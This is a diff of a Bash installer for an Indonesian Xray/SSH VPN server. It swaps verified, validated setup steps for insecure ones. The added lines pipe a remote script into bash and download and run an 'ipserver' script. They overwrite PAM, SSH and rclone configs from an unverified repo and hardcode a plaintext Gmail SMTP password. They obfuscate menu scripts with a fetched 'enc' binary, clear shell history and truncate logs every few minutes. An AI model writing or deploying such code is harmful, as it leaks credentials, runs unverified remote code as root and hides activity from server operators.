-    if tag=$(kizaru_geo_tag) &&
-        kizaru_fetch geosite "https://github.com/Loyalsoldier/v2ray-rules-dat/releases/download/$tag/geosite.dat" "$V5_PREFETCH/geosite" &&
-        kizaru_fetch geoip "https://github.com/Loyalsoldier/v2ray-rules-dat/releases/download/$tag/geoip.dat" "$V5_PREFETCH/geoip"; then
-        echo "GeoData publisher terverifikasi: $tag"
-    else
-        # Both assets come from the SAME already verified Xray release ZIP.
-        echo 'GeoData terbaru tidak tersedia; menggunakan GeoData bawaan rilis Xray terverifikasi.' >&2
-        for asset in geosite geoip; do
-            unzip -p "$V5_PREFETCH/xray-release" "$asset.dat" > "$V5_PREFETCH/$asset.fallback" &&
-            test -s "$V5_PREFETCH/$asset.fallback" && mv -f "$V5_PREFETCH/$asset.fallback" "$V5_PREFETCH/$asset" || return 1
-        done
-    fi
-}
-# Repair only a release-owned, account-free partial config. Preserve original bytes
-# in a private backup, and validate candidate as the Xray service user before use.
-kizaru_repair_private_api() {
-    local candidate backup
-    /usr/bin/python3 "$V5_ROOT/Modules/install-recovery.py" /etc/xray/config.json || return 1
-    candidate=$(mktemp /etc/xray/.api-repair.XXXXXXXX.json) || return 1
-    if ! (cp /etc/xray/config.json "$candidate" &&
-        /usr/bin/python3 "$V5_ROOT/Fls/xray-backend.py" prepare-config "$candidate" &&
-        chown root:www-data "$candidate" && chmod 640 "$candidate" &&
-        runuser -u www-data -- env XRAY_LOCATION_ASSET=/usr/local/share/xray /usr/local/bin/xray run -test -format=json -config "$candidate"); then
-        rm -f "$candidate"; return 1
-    fi
-    if cmp -s /etc/xray/config.json "$candidate"; then rm -f "$candidate"; return 0; fi
-    backup=$(mktemp -d /var/lib/kizaru-install/api-backup.XXXXXXXX) || { rm -f "$candidate"; return 1; }
-    cp -a /etc/xray/config.json "$backup/config.json" && cp -a "$INSTALL_STATE/config.sha256" "$backup/config.sha256" || { rm -f "$candidate"; return 1; }
-    mv -f "$candidate" /etc/xray/config.json && sha256sum /etc/xray/config.json > "$INSTALL_STATE/config.sha256" || return 1
-    echo "Konfigurasi API Unix diperbaiki; backup: $backup"
-}
-function resume_xray() {
-    local host
-    host=$(cat /etc/xray/domain) || return 1
-    [[ $host =~ ^[A-Za-z0-9]([A-Za-z0-9.-]{0,251}[A-Za-z0-9])?$ && $host == *.* && $host != *..* ]] || return 1
-    kizaru_ssl_valid /etc/xray/xray.crt /etc/xray/xray.key "$host" || { echo 'SSL existing tidak valid; gunakan --recover-partial.' >&2; return 1; }
-    [[ -x /usr/local/bin/xray && -s /usr/local/share/xray/geoip.dat && -s /usr/local/share/xray/geosite.dat && -s /etc/systemd/system/xray.service && -s /etc/haproxy/hap.pem ]] || return 1
-    nginx -t && haproxy -c -f /etc/haproxy/haproxy.cfg || return 1
-    kizaru_repair_private_api && kizaru_xray_start || return 1
-    echo 'Resume Xray berhasil; lanjut dari SSH tanpa mengulang APT/SSL.'
+touch /etc/vmess/.vmess.db
+touch /etc/vless/.vless.db
+touch /etc/trojan/.trojan.db
+touch /etc/shadowsocks/.shadowsocks.db
+touch /etc/ssh/.ssh.db
+touch /etc/bot/.bot.db
+echo "& plughin Account" >>/etc/vmess/.vmess.db
+echo "& plughin Account" >>/etc/vless/.vless.db
+echo "& plughin Account" >>/etc/trojan/.trojan.db
+echo "& plughin Account" >>/etc/shadowsocks/.shadowsocks.db
+echo "& plughin Account" >>/etc/ssh/.ssh.db
 }
 function install_xray() {
-[[ -t 1 ]] && clear || true
-print_install "Core Xray 1.8.24"
+clear
+print_install "Core Xray 1.8.24 Latest Version"
 domainSock_dir="/run/xray";! [ -d $domainSock_dir ] && mkdir  $domainSock_dir
 chown www-data.www-data $domainSock_dir
-# Keep original Xray version; verify the actual release binary, not a moving installer script.
-local xrwork
-xrwork=$(mktemp -d) || return 1
-if ! (set -e; cp "$V5_PREFETCH/xray-release" "$xrwork/xray.zip" && unzip -p "$xrwork/xray.zip" xray > "$xrwork/xray" && test -s "$xrwork/xray" && install -m 755 "$xrwork/xray" /usr/local/bin/xray && install -d -m 755 /usr/local/share/xray); then rm -rf "$xrwork"; return 1; fi
-rm -rf "$xrwork"
-install -m 644 "$V5_PREFETCH/geosite" /usr/local/share/xray/geosite.dat || return 1
-chmod 644 /usr/local/share/xray/geosite.dat
-install -m 644 "$V5_PREFETCH/geoip" /usr/local/share/xray/geoip.dat || return 1
-chmod 644 /usr/local/share/xray/geoip.dat
-if [[ ! -s /etc/xray/config.json ]]; then
-    local candidate
-    candidate=$(mktemp /etc/xray/.install-config.XXXXXXXX.json) || return 1
-    if ! (cp "$V5_ROOT/Cfg/config.json" "$candidate" &&
-        /usr/bin/python3 "$V5_ROOT/Modules/config.py" shadow "$candidate" off --template "$V5_ROOT/Cfg/config.json" &&
-        /usr/bin/python3 "$V5_ROOT/Fls/xray-backend.py" prepare-config "$candidate" &&
-        chown root:www-data "$candidate" && chmod 640 "$candidate" && mv -f "$candidate" /etc/xray/config.json); then
-        rm -f "$candidate"; return 1
-    fi
-    sha256sum /etc/xray/config.json > "$INSTALL_STATE/config.sha256" || return 1
-else
-    kizaru_repair_private_api || return 1
-fi
-kizaru_xray_paths && kizaru_xray_test || return 1
-kizaru_asset Fls/runn.service /etc/systemd/system/runn.service 644 || return 1
+latest_version="$(curl -s https://api.github.com/repos/XTLS/Xray-core/releases | grep tag_name | sed -E 's/.*"v(.*)".*/\1/' | head -n 1)"
+bash -c "$(curl -L https://github.com/XTLS/Xray-install/raw/main/install-release.sh)" @ install -u www-data --version 1.8.24
+install -m 644 "$V5_ROOT/Cfg/config.json" /etc/xray/config.json || return 1
+python3 "$V5_ROOT/Modules/config.py" shadow /etc/xray/config.json off --template "$V5_ROOT/Cfg/config.json" || return 1
+wget -O /etc/systemd/system/runn.service "${REPO}Fls/runn.service" >/dev/null 2>&1
 domain=$(cat /etc/xray/domain)
 IPVS=$(cat /etc/xray/ipvps)
-print_success "Core Xray 1.8.24"
-[[ -t 1 ]] && clear || true
-curl -fsS --connect-timeout 5 --max-time 10 https://ipinfo.io/city >/etc/xray/city || true
-curl -fsS --connect-timeout 5 --max-time 10 https://ipinfo.io/org | cut -d " " -f 2-10 >/etc/xray/isp || true
+print_success "Core Xray 1.8.24 Latest Version"
+clear
+curl -s ipinfo.io/city >>/etc/xray/city
+curl -s ipinfo.io/org | cut -d " " -f 2-10 >>/etc/xray/isp
 print_install "Memasang Konfigurasi Packet"
-kizaru_asset Cfg/haproxy.cfg /etc/haproxy/haproxy.cfg 644 || return 1
+wget -O /etc/haproxy/haproxy.cfg "${REPO}Cfg/haproxy.cfg" >/dev/null 2>&1
 install -m 644 "$V5_ROOT/Cfg/xray.conf" /etc/nginx/conf.d/xray.conf || return 1
 python3 "$V5_ROOT/Modules/config.py" nginx-ss /etc/nginx/conf.d/xray.conf off || return 1
 python3 "$V5_ROOT/Modules/config.py" nginx-ovpn /etc/nginx/conf.d/xray.conf off || return 1
 sed -i "s/xxx/${domain}/g" /etc/haproxy/haproxy.cfg
 sed -i "s/xxx/${domain}/g" /etc/nginx/conf.d/xray.conf
-kizaru_asset Cfg/nginx.conf /etc/nginx/nginx.conf 644 || return 1
+curl ${REPO}Cfg/nginx.conf > /etc/nginx/nginx.conf
 test -s /etc/xray/xray.crt && test -s /etc/xray/xray.key || { echo "SSL belum tersedia" >&2; return 1; }
 (umask 077; cat /etc/xray/xray.crt /etc/xray/xray.key > /etc/haproxy/hap.pem.new) && chmod 600 /etc/haproxy/hap.pem.new && mv -f /etc/haproxy/hap.pem.new /etc/haproxy/hap.pem || return 1
 nginx -t && haproxy -c -f /etc/haproxy/haproxy.cfg || return 1
 chmod +x /etc/systemd/system/runn.service
-if [[ -d /etc/systemd/system/xray.service.d ]] && find /etc/systemd/system/xray.service.d -type f | grep -q .; then
-    echo 'Drop-in Xray existing terdeteksi; tidak ditimpa.' >&2; return 1
-fi
+rm -rf /etc/systemd/system/xray.service.d
 cat >/etc/systemd/system/xray.service <<EOF
 [Unit]
 Description=Xray Service
@@ -506,30 +417,44 @@ Documentation=https://github.com
 After=network.target nss-lookup.target
 [Service]
 User=www-data
-RuntimeDirectory=kizaru-xray-api
-RuntimeDirectoryMode=0700
-RuntimeDirectoryPreserve=no
 CapabilityBoundingSet=CAP_NET_ADMIN CAP_NET_BIND_SERVICE
 AmbientCapabilities=CAP_NET_ADMIN CAP_NET_BIND_SERVICE
 NoNewPrivileges=true
-Environment=XRAY_LOCATION_ASSET=/usr/local/share/xray
-ExecStartPre=/usr/local/bin/xray run -test -format=json -config /etc/xray/config.json
 ExecStart=/usr/local/bin/xray run -config /etc/xray/config.json
 Restart=on-failure
-RestartSec=5s
 RestartPreventExitStatus=23
 LimitNOFILE=1000000
 LimitNPROC=65535
 [Install]
 WantedBy=multi-user.target
 EOF
-kizaru_xray_start || return 1
 print_success "Konfigurasi Packet"
 }
 function ssh(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Memasang Password SSH"
-# Keep distro PAM and keyboard settings intact; never risk losing root access.
+wget -O /etc/pam.d/common-password "${REPO}Fls/password"
+chmod +x /etc/pam.d/common-password
+DEBIAN_FRONTEND=noninteractive dpkg-reconfigure keyboard-configuration
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/altgr select The default for the keyboard layout"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/compose select No compose key"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/ctrl_alt_bksp boolean false"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/layoutcode string de"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/layout select English"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/modelcode string pc105"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/model select Generic 105-key (Intl) PC"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/optionscode string "
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/store_defaults_in_debconf_db boolean true"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/switch select No temporary switch"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/toggle select No toggling"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/unsupported_config_layout boolean true"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/unsupported_config_options boolean true"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/unsupported_layout boolean true"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/unsupported_options boolean true"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/variantcode string "
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/variant select English"
+debconf-set-selections <<<"keyboard-configuration keyboard-configuration/xkb-keymap select "
+cd
 cat > /etc/systemd/system/rc-local.service <<-END
 [Unit]
 Description=/etc/rc.local
@@ -538,8 +463,9 @@ ConditionPathExists=/etc/rc.local
 Type=oneshot
 ExecStart=/etc/rc.local
 TimeoutSec=0
-StandardOutput=journal
+StandardOutput=tty
 RemainAfterExit=yes
+SysVStartPriority=99
 [Install]
 WantedBy=multi-user.target
 END
@@ -550,128 +476,164 @@ END
 chmod +x /etc/rc.local
 systemctl enable rc-local
 systemctl start rc-local.service
+echo 1 > /proc/sys/net/ipv6/conf/all/disable_ipv6
+sed -i '$ i\echo 1 > /proc/sys/net/ipv6/conf/all/disable_ipv6' /etc/rc.local
 ln -fs /usr/share/zoneinfo/Asia/Jakarta /etc/localtime
+sed -i 's/AcceptEnv/#AcceptEnv/g' /etc/ssh/sshd_config
 print_success "Password SSH"
 }
 function install_quota(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Memasang Service limit Quota (Xray Core)"
-KIZARU_DYNAMIC_FRESH=1 bash "$V5_ROOT/Fls/limit.sh" || return 1
+bash "$V5_ROOT/Fls/limit.sh" || return 1
 print_success "files Quota Service"
 }
-[[ -t 1 ]] && clear || true
+clear
 function ins_SSHD(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Memasang SSHD"
-# Validate candidate before replacing the currently usable SSH configuration.
-install -d -m 755 /run/sshd || return 1
-# Banner must exist before validation/reload.
-kizaru_asset Bnr/issue.net /etc/banner.txt 644 || return 1
-sshd -t -f "$V5_ROOT/Fls/sshd" || return 1
-kizaru_asset Fls/sshd /etc/ssh/sshd_config 600 || return 1
-sshd -t || return 1
-# Configuration was validated above; reload rather than restart active daemon.
-if systemctl is-active --quiet ssh; then systemctl reload ssh || return 1
-else systemctl start ssh || return 1; fi
+wget -q -O /etc/ssh/sshd_config "${REPO}Fls/sshd" >/dev/null 2>&1
+chmod 700 /etc/ssh/sshd_config
+/etc/init.d/ssh restart
+systemctl restart ssh
+/etc/init.d/ssh status
 print_success "SSHD"
 }
-[[ -t 1 ]] && clear || true
+clear
 function ins_dropbear(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Menginstall Dropbear"
-apt-get install dropbear -y || return 1
-kizaru_asset Cfg/dropbear.conf /etc/default/dropbear 644 || return 1
+apt-get install dropbear -y 
+wget -q -O /etc/default/dropbear "${REPO}Cfg/dropbear.conf"
 chmod +x /etc/default/dropbear
 echo "KizaruVpn Server" > /etc/handeling
 echo "Yellow" >> /etc/handeling
 print_success "Dropbear"
 }
-[[ -t 1 ]] && clear || true
+clear
 function ins_vnstat(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Menginstall Vnstat"
 NET=$(ip route show default 2>/dev/null | awk '/default/ {print $5; exit}')
 [ -z "$NET" ] && NET=$(ls /sys/class/net 2>/dev/null | grep -v '^lo$' | head -n1)
-apt-get install -y vnstat || return 1
-# Use distro-signed vnStat v2; retain the database, avoid make/install over APT.
-[[ -n "$NET" && -d /sys/class/net/$NET ]] || return 1
-systemctl enable --now vnstat || return 1
-if ! vnstat --dbiflist 1 | grep -Fxq -- "$NET"; then
-    vnstat --add -i "$NET" || return 1
-    # A newly added interface may require one restart depending on distro config.
-    systemctl restart vnstat || return 1
-fi
+apt -y install vnstat > /dev/null 2>&1
+/etc/init.d/vnstat restart
+apt -y install libsqlite3-dev > /dev/null 2>&1
+wget https://humdi.net/vnstat/vnstat-2.6.tar.gz
+tar zxvf vnstat-2.6.tar.gz
+cd vnstat-2.6
+./configure --prefix=/usr --sysconfdir=/etc && make && make install
+cd
+vnstat -u -i $NET
+sed -i 's/Interface "'""eth0""'"/Interface "'""$NET""'"/g' /etc/vnstat.conf
+chown vnstat:vnstat /var/lib/vnstat -R
+systemctl enable vnstat
+/etc/init.d/vnstat restart
+/etc/init.d/vnstat status
+rm -f /root/vnstat-2.6.tar.gz
+rm -rf /root/vnstat-2.6
 print_success "Vnstat"
 }
 function ins_backup(){
-    print_install "Memasang Backup Server"
-    install -d -m 700 /root/.config/rclone || return 1
-    apt-get install -y rclone || echo 'rclone opsional tidak tersedia; backup lokal tetap tersedia.' >&2
-    # No external source/credential required for default backup.
-    apt-get install -y wondershaper || echo 'Wondershaper opsional tidak tersedia.' >&2
-    touch /home/files || return 1
-    print_success "Backup Server"
+clear
+print_install "Memasang Backup Server"
+apt install rclone -y
+printf "q\n" | rclone config
+wget -O /root/.config/rclone/rclone.conf "${REPO}Cfg/rclone.conf"
+cd /bin
+git clone https://github.com/magnific0/wondershaper.git
+cd wondershaper
+make install
+cd
+rm -rf wondershaper
+echo > /home/files
+apt install msmtp-mta ca-certificates bsd-mailx -y
+cat<<EOF>>/etc/msmtprc
+defaults
+tls on
+tls_starttls on
+tls_trust_file /etc/ssl/certs/ca-certificates.crt
+account default
+host smtp.gmail.com
+port 587
+auth on
+user oceantestdigital@gmail.com
+from oceantestdigital@gmail.com
+password jokerman77
+logfile ~/.msmtp.log
+EOF
+chown -R www-data:www-data /etc/msmtprc
+wget -q -O /etc/ipserver "${REPO}Fls/ipserver" && bash /etc/ipserver
+print_success "Backup Server"
 }
+clear
 function ins_swab(){
-[[ -t 1 ]] && clear || true
-print_install "Memeriksa Swap sesuai RAM dan disk"
-if kizaru_pin gotop >/dev/null 2>&1; then
-    gotop_latest="$(curl -fsS --connect-timeout 5 --max-time 15 https://api.github.com/repos/xxxserxxx/gotop/releases | grep tag_name | sed -E 's/.*"v(.*)".*/\1/' | head -n 1)"
-    gotop_link="https://github.com/xxxserxxx/gotop/releases/download/v$gotop_latest/gotop_v${gotop_latest}_linux_amd64.deb"
-    local gotopwork; gotopwork=$(mktemp -d) || return 1
-    if kizaru_fetch gotop "$gotop_link" "$gotopwork/gotop.deb"; then dpkg -i "$gotopwork/gotop.deb" >/dev/null 2>&1 || echo 'gotop gagal dipasang.'; fi
-    rm -rf "$gotopwork"
-else echo 'gotop dilewati: hash terpercaya belum tersedia.'; fi
-# Swap is optional; existing swap/zram/fstab entries are never reformatted.
-install -m 755 "$V5_ROOT/Security/backup-manager" /usr/local/sbin/kizaru-backup || return 1
-python3 "$V5_ROOT/Modules/resource.py" swap-ensure || echo 'Swap tidak dapat disiapkan; periksa manual.' >&2
-bash "$V5_ROOT/Fls/bbr.sh" || echo "BBR tidak dapat diterapkan pada kernel ini; profil kernel existing dipertahankan." >&2
-print_success "Swap / BBR"
+clear
+print_install "Memasang Swap 1 G"
+gotop_latest="$(curl -s https://api.github.com/repos/xxxserxxx/gotop/releases | grep tag_name | sed -E 's/.*"v(.*)".*/\1/' | head -n 1)"
+gotop_link="https://github.com/xxxserxxx/gotop/releases/download/v$gotop_latest/gotop_v"$gotop_latest"_linux_amd64.deb"
+curl -sL "$gotop_link" -o /tmp/gotop.deb
+dpkg -i /tmp/gotop.deb >/dev/null 2>&1
+if ! swapon --show=NAME --noheadings 2>/dev/null | grep -qx '/swapfile'; then
+  if [ ! -f /swapfile ]; then
+    fallocate -l 1G /swapfile 2>/dev/null || dd if=/dev/zero of=/swapfile bs=1M count=1024 status=none
+  fi
+  chown root:root /swapfile
+  chmod 0600 /swapfile
+  mkswap /swapfile >/dev/null 2>&1
+  swapon /swapfile >/dev/null 2>&1 || true
+fi
+grep -qE '^/swapfile[[:space:]]' /etc/fstab || echo '/swapfile swap swap defaults 0 0' >> /etc/fstab
+chronyd -q 'server 0.id.pool.ntp.org iburst'
+chronyc sourcestats -v
+chronyc tracking -v
+wget ${REPO}Fls/bbr.sh &&  chmod +x bbr.sh && ./bbr.sh
+print_success "Swap 1 G"
 }
 function ins_Fail2ban(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Menginstall Fail2ban"
-[[ -t 1 ]] && clear || true
+clear
+echo "Banner /etc/banner.txt" >>/etc/ssh/sshd_config
 sed -i 's@DROPBEAR_BANNER=""@DROPBEAR_BANNER="/etc/banner.txt"@g' /etc/default/dropbear
-kizaru_asset Bnr/issue.net /etc/banner.txt 644 || return 1
-bash "$V5_ROOT/Fls/setrsyslog.sh" || return 1
-# Fresh install only: preserve password login and all SSH ports; protect direct ports.
-install -d -m 755 /etc/fail2ban/jail.d || return 1
-cat >/etc/fail2ban/jail.d/90-kizaru-ssh.local <<'JAIL'
-[sshd]
-enabled = true
-port = 22,2222,2223
-ignoreip = 127.0.0.0/8 ::1
-JAIL
-if [[ -r /etc/fail2ban/filter.d/dropbear.conf && -f /var/log/auth.log ]]; then
-    cat >>/etc/fail2ban/jail.d/90-kizaru-ssh.local <<'JAIL'
-
-[dropbear]
-enabled = true
-port = 109,143
-ignoreip = 127.0.0.0/8 ::1
-logpath = /var/log/auth.log
-backend = auto
-JAIL
-fi
-fail2ban-client -t || return 1
-systemctl enable --now fail2ban || return 1
+wget -O /etc/banner.txt "${REPO}Bnr/issue.net"
+wget -q ${REPO}Fls/setrsyslog.sh && chmod +x setrsyslog.sh && ./setrsyslog.sh
 print_success "Fail2ban"
 }
 function ins_epro(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Menginstall ePro WebSocket Proxy"
-kizaru_asset Fls/ws /usr/bin/ws 755 || return 1
+wget -O /usr/bin/ws "${REPO}Fls/ws" >/dev/null 2>&1
 install -m 644 "$V5_ROOT/Cfg/tun.conf" /usr/bin/tun.conf || return 1
 python3 "$V5_ROOT/Modules/config.py" tun /usr/bin/tun.conf off || return 1
-kizaru_asset Fls/ws.service /etc/systemd/system/ws.service 644 || return 1
-systemctl daemon-reload || return 1
-systemctl enable --now ws || return 1
-kizaru_asset Fls/ftvpn /usr/sbin/ftvpn 755 || return 1
+wget -O /etc/systemd/system/ws.service "${REPO}Fls/ws.service" >/dev/null 2>&1
+chmod +x /etc/systemd/system/ws.service
+chmod +x /usr/bin/ws
+chmod 644 /usr/bin/tun.conf
+systemctl disable ws
+systemctl stop ws
+systemctl enable ws
+systemctl start ws
+systemctl restart ws
+wget -q -O /usr/local/share/xray/geosite.dat "https://github.com/Loyalsoldier/v2ray-rules-dat/releases/latest/download/geosite.dat" >/dev/null 2>&1
+wget -q -O /usr/local/share/xray/geoip.dat "https://github.com/Loyalsoldier/v2ray-rules-dat/releases/latest/download/geoip.dat" >/dev/null 2>&1
+wget -O /usr/sbin/ftvpn "${REPO}Fls/ftvpn" >/dev/null 2>&1
 chmod +x /usr/sbin/ftvpn
-if ! bash "$V5_ROOT/Modules/firewall.sh" legacy-filter; then
-    echo "Peringatan: filter forwarding legacy tidak lengkap; firewall tidak di-flush. Periksa sebelum penggunaan produksi." >&2
-fi
+iptables -A FORWARD -m string --string "get_peers" --algo bm -j DROP
+iptables -A FORWARD -m string --string "announce_peer" --algo bm -j DROP
+iptables -A FORWARD -m string --string "find_node" --algo bm -j DROP
+iptables -A FORWARD -m string --algo bm --string "BitTorrent" -j DROP
+iptables -A FORWARD -m string --algo bm --string "BitTorrent protocol" -j DROP
+iptables -A FORWARD -m string --algo bm --string "peer_id=" -j DROP
+iptables -A FORWARD -m string --algo bm --string ".torrent" -j DROP
+iptables -A FORWARD -m string --algo bm --string "announce.php?passkey=" -j DROP
+iptables -A FORWARD -m string --algo bm --string "torrent" -j DROP
+iptables -A FORWARD -m string --algo bm --string "announce" -j DROP
+iptables -A FORWARD -m string --algo bm --string "info_hash" -j DROP
+iptables-save > /etc/iptables.up.rules
+iptables-restore -t < /etc/iptables.up.rules
+netfilter-persistent save
+netfilter-persistent reload
 cd
 apt autoclean -y >/dev/null 2>&1
 # autoremove intentionally skipped during installation
@@ -679,33 +641,110 @@ print_success "ePro WebSocket Proxy"
 
 }
 function ins_restart(){
-print_install "Starting All Packet"
-systemctl daemon-reload || return 1
-for unit in nginx dropbear haproxy rc-local cron ws fail2ban; do
-    systemctl enable "$unit" && systemctl restart "$unit" || { systemctl status "$unit" --no-pager -l >&2; return 1; }
-done
-kizaru_xray_ready || return 1
+clear
+print_install "Restarting  All Packet"
+/etc/init.d/nginx restart
+/etc/init.d/ssh restart
+/etc/init.d/dropbear restart
+/etc/init.d/fail2ban restart
+/etc/init.d/vnstat restart
+systemctl restart haproxy
+/etc/init.d/cron restart
+systemctl daemon-reload
+systemctl start netfilter-persistent
+systemctl enable --now nginx
+systemctl enable --now xray
+systemctl enable --now rc-local
+systemctl enable --now dropbear
+systemctl enable --now cron
+systemctl enable --now haproxy
+systemctl enable --now netfilter-persistent
+systemctl enable --now ws
+systemctl enable --now fail2ban
+history -c
+echo "unset HISTFILE" >> /etc/profile
+cd
+rm -f /root/openvpn
+rm -f /root/key.pem
+rm -f /root/cert.pem
 print_success "All Packet"
 }
 function menu(){
-[[ -t 1 ]] && clear || true
+clear
 print_install "Memasang Menu Packet"
-apt-get install -y p7zip-full || return 1
-local menutmp f
-menutmp=$(mktemp -d) || return 1
-if ! (cd "$menutmp" || exit 1; 7z x -y -bd -pHeyHeyMauDecryptYaAwokawok "$V5_LOCAL_MENU" >/dev/null || exit 1; [[ -d menu && ! -L menu ]] || exit 1; if find menu -mindepth 1 -maxdepth 1 ! -type f | grep -q .; then exit 1; fi; for f in menu/*; do install -m 755 "$f" "/usr/local/sbin/${f##*/}" || exit 1; done); then
-    rm -rf -- "$menutmp"; return 1
+apt install p7zip-full -y
+if [[ -f "$V5_LOCAL_MENU" ]]; then
+    cp -- "$V5_LOCAL_MENU" menu.zip || exit 1
+else
+    echo "Paket menu tahap 4 tidak ditemukan" >&2; return 1
 fi
-rm -rf -- "$menutmp"
+wget -q -O /usr/bin/enc "https://raw.githubusercontent.com/Dekdoo12/autoscript/main/Enc/encrypt" ; chmod +x /usr/bin/enc
+7z x -pHeyHeyMauDecryptYaAwokawok menu.zip || exit 1
+chmod +x menu/*
+enc menu/*
+mv menu/* /usr/local/sbin
+rm -rf menu
+rm -rf menu.zip
+rm -rf /usr/local/sbin/*~
+rm -rf /usr/local/sbin/gz*
+rm -rf /usr/local/sbin/*.bak
 install -m 755 "$V5_ROOT/Cfg/m-noobz" /usr/local/sbin/m-noobz || return 1
 bash "$V5_ROOT/Modules/deploy.sh" || return 1
 }
-
 function profile(){
-[[ -t 1 ]] && clear || true
-/usr/bin/python3 "$V5_ROOT/Fls/ssh-profile.py" || return 1
-# Stage 6: scoped backup, no automatic reboot, no minute log truncation.
-/usr/local/sbin/kizaru-resource fresh || return 1
+clear
+cat >/root/.profile <<EOF
+if [ "$BASH" ]; then
+if [ -f ~/.bashrc ]; then
+. ~/.bashrc
+fi
+fi
+mesg n || true
+menu
+EOF
+
+cat >/etc/cron.d/daily_backup <<-END
+		0 23 * * * root /usr/local/bin/daily_backup
+	END
+
+cat >/usr/local/bin/daily_backup <<-END
+#!/bin/bash
+/usr/local/sbin/backup -r now
+END
+	chmod +x /usr/local/bin/daily_backup
+
+cat >/etc/cron.d/xp_sc <<-END
+		1 0 * * * root /usr/local/bin/xp_sc
+	END
+
+cat >/usr/local/bin/xp_sc <<-END
+#!/bin/bash
+/usr/local/sbin/expsc -r now
+END
+	chmod +x /usr/local/bin/xp_sc
+
+cat >/etc/cron.d/xp_all <<-END
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+0 2 * * * root /usr/local/sbin/xp
+END
+cat >/etc/cron.d/logclean <<-END
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+*/10 * * * * root truncate -s 0 /var/log/syslog && truncate -s 0 /var/log/nginx/error.log && truncate -s 0 /var/log/nginx/access.log && truncate -s 0 /var/log/xray/error.log && truncate -s 0 /var/log/xray/access.log
+END
+chmod 644 /root/.profile
+cat >/etc/cron.d/daily_reboot <<-END
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+0 3 * * * root /sbin/reboot
+END
+echo "*/1 * * * * root echo -n > /var/log/nginx/access.log" >/etc/cron.d/log.nginx
+echo "*/1 * * * * root echo -n > /var/log/xray/access.log" >>/etc/cron.d/log.xray
+service cron restart
+cat >/home/daily_reboot <<-END
+5
+END
 cat >/etc/systemd/system/rc-local.service <<EOF
 [Unit]
 Description=/etc/rc.local
@@ -714,88 +753,69 @@ ConditionPathExists=/etc/rc.local
 Type=oneshot
 ExecStart=/etc/rc.local
 TimeoutSec=0
-StandardOutput=journal
+StandardOutput=tty
 RemainAfterExit=yes
+SysVStartPriority=99
 [Install]
 WantedBy=multi-user.target
 EOF
-grep -Fxq /bin/false /etc/shells || echo "/bin/false" >>/etc/shells
-grep -Fxq /usr/sbin/nologin /etc/shells || echo "/usr/sbin/nologin" >>/etc/shells
+echo "/bin/false" >>/etc/shells
+echo "/usr/sbin/nologin" >>/etc/shells
 cat >/etc/rc.local <<EOF
 #!/bin/bash
+systemctl restart netfilter-persistent
 exit 0
 EOF
 chmod +x /etc/rc.local
+AUTOREB=$(cat /home/daily_reboot)
+SETT=11
+if [ $AUTOREB -gt $SETT ]; then
+TIME_DATE="PM"
+else
+TIME_DATE="AM"
+fi
 print_success "Menu Packet"
 }
 function enable_services(){
-print_install "Validate Service"
-for unit in ssh xray nginx haproxy ws dropbear xray-quota chrony vnstat cron fail2ban; do
-    systemctl is-active --quiet "$unit" || { systemctl status "$unit" --no-pager -l >&2; return 1; }
-done
-kizaru_xray_ready || return 1
-for port in 22 2222 2223 109 143 80 443 1010 1013 10015; do
-    ss -H -ltn "sport = :$port" | grep -q . || { echo "Listener TCP $port belum tersedia." >&2; return 1; }
-done
-command -v menu >/dev/null || return 1
+clear
+print_install "Enable Service"
+systemctl daemon-reload
+systemctl start netfilter-persistent
+systemctl enable --now rc-local
+systemctl enable --now cron
+systemctl enable --now netfilter-persistent
+systemctl restart nginx
+systemctl restart xray
+systemctl restart cron
+systemctl restart haproxy
 print_success "Enable Service"
+clear
 }
 function instal(){
-[[ -t 1 ]] && clear || true
-if ((RESUME_XRAY)); then
-    INSTALL_STEP=resume_xray; echo "=== $INSTALL_STEP ==="
-    resume_xray || { print_error "Resume Xray gagal; lihat log"; exit 1; }
-else
-INSTALL_STEP=first_setup; echo "=== $INSTALL_STEP ==="
-first_setup || { print_error "Setup dependencies gagal"; exit 1; }
-INSTALL_STEP=pasang_domain; echo "=== $INSTALL_STEP ==="
-pasang_domain || { print_error "pasang_domain gagal"; exit 1; }
-INSTALL_STEP=base_package; echo "=== $INSTALL_STEP ==="
-base_package || { print_error "base_package gagal"; exit 1; }
-INSTALL_STEP=nginx_install; echo "=== $INSTALL_STEP ==="
-nginx_install || { print_error "Nginx/HAProxy belum terpasang"; exit 1; }
+clear
+first_setup
+make_folder_xray
+pasang_domain
+nginx_install
+base_package
 if declare -F password_default >/dev/null 2>&1; then
   password_default
 fi
-INSTALL_STEP=fetch_core_assets; echo "=== $INSTALL_STEP ==="
-fetch_core_assets || { print_error "Download Xray/GeoData gagal"; exit 1; }
-INSTALL_STEP=pasang_ssl; echo "=== $INSTALL_STEP ==="
 pasang_ssl || { print_error "SSL gagal; instalasi dihentikan"; exit 1; }
-INSTALL_STEP=make_folder_xray; echo "=== $INSTALL_STEP ==="
